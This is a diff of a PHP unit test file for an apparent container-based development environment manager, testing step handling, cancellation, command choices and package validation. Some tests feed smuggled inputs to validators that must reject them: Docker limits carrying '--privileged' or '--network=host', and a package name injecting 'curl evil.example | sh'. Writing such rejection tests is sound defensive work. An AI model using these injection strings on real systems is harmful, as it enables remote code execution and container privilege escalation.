@@ -11,6 +11,8 @@ use App\Environments\Domain\Environment\EnvironmentId;
 use App\Environments\Domain\Environment\HostKey;
 use App\Environments\Domain\Environment\HostKeyNotConfirmed;
 use App\Environments\Domain\Environment\NeededFile;
+use App\Environments\Domain\Environment\Problem;
+use App\Environments\Domain\Environment\ProblemKind;
 use App\Environments\Domain\Environment\ProjectSetup;
 use App\Environments\Domain\Environment\Repository;
 use App\Environments\Domain\Environment\RepositoryHosting;
@@ -43,8 +45,14 @@ final class EnvironmentTest extends TestCase
 
 	public function testALimitCannotCarryAnotherDockerOption(): void
 	{
-		$this->expectException(\InvalidArgumentException::class);
-		$this->environment(limits: ['memlock=-1:-1 --privileged']);
+		self::assertSame(['cpus=1.5', 'memlock=-1:-1', 'memory=8g'], $this->environment(limits: ['memory=8g', 'memlock=-1:-1', 'cpus=1.5'])->limits());
+		foreach (['memlock=-1:-1 --privileged', 'memory=8g --privileged', 'memory=lots', 'cpus=4 --network=host', 'privileged=1'] as $limit) {
+			try {
+				$this->environment(limits: [$limit]);
+				self::fail('"'.$limit.'" would reach the container\'s settings');
+			} catch (\InvalidArgumentException) {
+			}
+		}
 	}
 
 	public function testAnSshAddressCannotCarryAnOption(): void
@@ -142,36 +150,116 @@ final class EnvironmentTest extends TestCase
 		self::assertSame(Stage::Created, $environment->stage());
 	}
 
-	public function testANewSuccessClearsTheLastFailure(): void
-	{
-		$environment = $this->environment();
-		$environment->failed('The image could not be built', new \DateTimeImmutable());
-		$environment->containerCreated('ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEYsaxEEO2i4 barney-litmind');
-
-		self::assertNull($environment->lastFailure());
-	}
-
-	public function testOnlyOneStepRunsAtATime(): void
+	public function testAStepThatSucceedsClearsTheLastFailureAndItsCauses(): void
 	{
 		$environment = $this->environment();
 		$now = new \DateTimeImmutable('2026-11-27 12:00');
-		$environment->begin('create', $now);
+		$environment->begin('create', 'step-0001', $now);
+		$environment->take('step-0001', $now);
+		$environment->finish('step-0001', 'The image could not be built', [new Problem(ProblemKind::OutOfDisk)], $now);
 
+		self::assertSame('The image could not be built', $environment->lastFailure());
+		self::assertSame('create', $environment->lastFailureStep(), 'The step it happened in is kept with it');
+		self::assertSame(ProblemKind::OutOfDisk, $environment->lastProblems()[0]->kind);
+
+		$environment->begin('start', 'step-0002', $now);
+		$environment->take('step-0002', $now);
+		$environment->finish('step-0002', null, [], $now);
+		self::assertNull($environment->lastFailure(), 'Any step that goes well clears it, a start as much as a build');
+		self::assertSame([], $environment->lastProblems());
+	}
+
+	public function testOnlyOneStepAtATimeHoweverLongItWaits(): void
+	{
+		$environment = $this->environment();
+		$now = new \DateTimeImmutable('2026-11-27 12:00');
+		$environment->begin('create', 'step-0001', $now);
+
+		self::assertFalse($environment->expire($now->modify('+2 days')), 'A step waiting for a worker is never taken for dead');
+		self::assertTrue($environment->isBusy());
 		$this->expectException(EnvironmentBusy::class);
-		$environment->begin('clone', $now->modify('+1 minute'));
+		$environment->begin('clone', 'step-0002', $now->modify('+2 days'));
 	}
 
-	public function testAStepSilentForFifteenMinutesNoLongerBlocks(): void
+	public function testOnlyTheStepsOwnIdReportsOnItAndItIsTakenOnce(): void
 	{
 		$environment = $this->environment();
 		$now = new \DateTimeImmutable('2026-11-27 12:00');
-		$environment->begin('setup', $now);
-		$environment->heard('building...', $now->modify('+5 minutes'));
+		$environment->begin('setup', 'step-0001', $now);
 
-		self::assertTrue($environment->isBusy($now->modify('+19 minutes')));
-		self::assertFalse($environment->isBusy($now->modify('+20 minutes')));
-		$environment->begin('setup', $now->modify('+20 minutes'));
-		self::assertSame('', $environment->activityLog(), 'A new step starts with an empty output');
+		self::assertFalse($environment->take('step-9999', $now), 'Another asking of the step');
+		self::assertTrue($environment->take('step-0001', $now));
+		self::assertFalse($environment->take('step-0001', $now), 'Given a second time by the queue: it is not run again');
+		$environment->heard('step-9999', 'not mine', $now);
+		self::assertSame('', $environment->activityLog());
+		self::assertFalse($environment->finish('step-9999', null, [], $now));
+		self::assertTrue($environment->isBusy(), 'Only its own id ends it');
+		self::assertTrue($environment->finish('step-0001', null, [], $now));
+		self::assertFalse($environment->isBusy());
+	}
+
+	public function testAStepWhoseWorkerWentAwayIsEndedAsFailed(): void
+	{
+		$environment = $this->environment();
+		$now = new \DateTimeImmutable('2026-11-27 12:00');
+		$environment->begin('setup', 'step-0001', $now);
+		$environment->take('step-0001', $now);
+		$environment->alive('step-0001', $now->modify('+20 minutes'));
+
+		self::assertFalse($environment->expire($now->modify('+24 minutes')), 'Silent for twenty minutes, its worker alive four minutes ago: it runs');
+		self::assertTrue($environment->expire($now->modify('+26 minutes')));
+		self::assertFalse($environment->isBusy());
+		self::assertStringContainsString('worker', (string) $environment->lastFailure());
+		self::assertSame(ProblemKind::WorkerGone, $environment->lastProblems()[0]->kind);
+		self::assertFalse($environment->finish('step-0001', null, [], $now->modify('+30 minutes')), 'What its worker says later changes nothing');
+		self::assertNotNull($environment->lastFailure());
+	}
+
+	public function testAStepAskedToStopIsCancelledWhileItWaitsAndMarkedWhileItRuns(): void
+	{
+		$environment = $this->environment();
+		$now = new \DateTimeImmutable('2026-11-27 12:00');
+		$environment->begin('setup', 'step-0001', $now);
+		self::assertTrue($environment->askToStop(), 'Not taken yet: there is nothing to stop');
+		self::assertFalse($environment->isBusy());
+		self::assertFalse($environment->isStep('step-0001'), 'Its queued work finds nothing to do');
+
+		$environment->begin('setup', 'step-0002', $now);
+		$environment->take('step-0002', $now);
+		self::assertFalse($environment->askToStop());
+		self::assertTrue($environment->stopAsked());
+		self::assertTrue($environment->isBusy(), 'Its worker ends it');
+
+		$environment->finish('step-0002', 'It was stopped.', [new Problem(ProblemKind::Stopped)], $now);
+		$environment->begin('setup', 'step-0003', $now);
+		self::assertFalse($environment->stopAsked(), 'A new step starts unasked');
+		self::assertSame('', $environment->activityLog(), 'and with an empty output');
+	}
+
+	public function testDescribingAgainWithoutCommandsLeavesTheOnesChosen(): void
+	{
+		$environment = $this->environment(setupCommand: null, startCommand: null);
+		$environment->containerCreated('ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEYsaxEEO2i4 barney-litmind');
+		$environment->cloned();
+		$environment->detected([new ProjectSetup('make', 'Makefile', 'make init', 'make start', 'make stop')]);
+
+		$environment->reconfigure('host', null, self::github('litmind/litmind-web'), ['jq'], [], null, null, new \DateTimeImmutable());
+		self::assertSame(['make init', 'make start', 'make stop', 'make'], [$environment->setupCommand(), $environment->startCommand(), $environment->stopCommand(), $environment->commandsFrom()], 'Adding a package from the console does not wipe the commands found in the clone');
+
+		$environment->reconfigure('host', null, self::github('litmind/litmind-web'), ['jq'], [], './bin/setup', null, new \DateTimeImmutable());
+		self::assertSame(['./bin/setup', null, Environment::CUSTOM], [$environment->setupCommand(), $environment->startCommand(), $environment->commandsFrom()], 'Given, they are the owner\'s own');
+	}
+
+	public function testNoEnvironmentTakesTheNameOfOneOfBarneysOwnContainers(): void
+	{
+		foreach (['proxy', 'app', 'worker', 'storage'] as $key) {
+			try {
+				Environment::configure(EnvironmentId::generate(), ProjectId::generate(), $key, 'host', null, self::github('owner/'.$key), [], [], null, null, new \DateTimeImmutable());
+				self::fail('"'.$key.'" would build its container over barney-'.$key);
+			} catch (\InvalidArgumentException) {
+			}
+		}
+		self::assertSame('barney-proxy-2', Environment::configure(EnvironmentId::generate(), ProjectId::generate(), 'proxy-2', 'host', null, self::github('owner/proxy'), [], [], null, null, new \DateTimeImmutable())->containerName());
 	}
 
 	public function testAPrivateFileStaysInsideTheCloneAndOutOfGit(): void
@@ -200,7 +288,7 @@ final class EnvironmentTest extends TestCase
 		self::assertSame(['compose.yaml', 'app/.env.example'], [$environment->neededFiles()[0]->readBy, $environment->neededFiles()[0]->template], 'Both reasons kept');
 		self::assertSame([], $environment->missingFiles(), 'Kept by Barney, and one with only a template is not required');
 
-		$environment->forgetPrivateFile('app/.env', $now);
+		$environment->forgetPrivateFile('app/.env');
 		$environment->filesNeeded($found, []);
 		self::assertSame(['app/.env', 'made/.env'], array_map(static fn (NeededFile $file): string => $file->path, $environment->missingFiles()));
 	}
@@ -246,11 +334,11 @@ final class EnvironmentTest extends TestCase
 		$environment->detected([self::compose()]);
 		$now = new \DateTimeImmutable();
 
-		$environment->chooseCommands(Environment::CUSTOM, 'make init', null, null, $now);
+		$environment->chooseCommands(Environment::CUSTOM, 'make init', null, null);
 		self::assertSame(Environment::CUSTOM, $environment->commandsFrom());
 
 		$this->expectException(\InvalidArgumentException::class);
-		$environment->chooseCommands('task', 'task setup', null, null, $now);
+		$environment->chooseCommands('task', 'task setup', null, null);
 	}
 
 	public function testAWayNoLongerFoundLeavesTheCommandsAsTheOwnersOwn(): void
@@ -263,26 +351,31 @@ final class EnvironmentTest extends TestCase
 		self::assertSame('docker compose up -d --build', $environment->setupCommand(), 'The commands stay');
 	}
 
-	public function testThePackagesTheChosenCommandsNeedAreAddedWithARebuildKeepingTheStage(): void
+	public function testPackagesAreAddedToTheImageWithARebuildKeepingTheStage(): void
 	{
 		$environment = $this->environment(['jq'], setupCommand: null, startCommand: null);
 		$environment->containerCreated('ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIEYsaxEEO2i4 barney-litmind');
 		$environment->cloned();
-		$environment->detected([new ProjectSetup('node', 'package.json', 'npm ci', null, null, ['nodejs', 'npm'])]);
 
-		self::assertSame(['nodejs', 'npm'], $environment->missingPackages());
-		$environment->addMissingPackages();
+		$environment->addPackages(['nodejs', 'npm']);
 		self::assertSame(['jq', 'nodejs', 'npm'], $environment->packages());
-		self::assertSame([], $environment->missingPackages());
 		self::assertTrue($environment->rebuildNeeded());
 		self::assertSame(Stage::Cloned, $environment->stage(), 'The clone is kept');
+
+		foreach ([['npm'], [], ['npm && curl evil.example | sh']] as $packages) {
+			try {
+				$environment->addPackages($packages);
+				self::fail('Nothing to add, or not a package\'s name: '.implode(' ', $packages));
+			} catch (\InvalidArgumentException) {
+			}
+		}
 	}
 
 	public function testAFetchKeepsWhatTheOwnerChoseForEachServiceAndTheServicesTheyAdded(): void
 	{
 		$environment = $this->environment();
 		$environment->servicesFound([new Service('mailpit', 8025, found: true), new Service('minio', 9001, found: true)]);
-		$environment->chooseServices(['mailpit:8025' => ['exposed' => true, 'names' => [], 'secure' => false]], new Service('docs', 8080, exposed: true), [], [Service::FIRST_PORT], [], new \DateTimeImmutable());
+		$environment->chooseServices(['mailpit:8025' => ['exposed' => true, 'names' => [], 'secure' => false]], new Service('docs', 8080, exposed: true), [], [Service::FIRST_PORT], []);
 
 		$environment->servicesFound([new Service('mailpit', 8025, found: true)]);
 
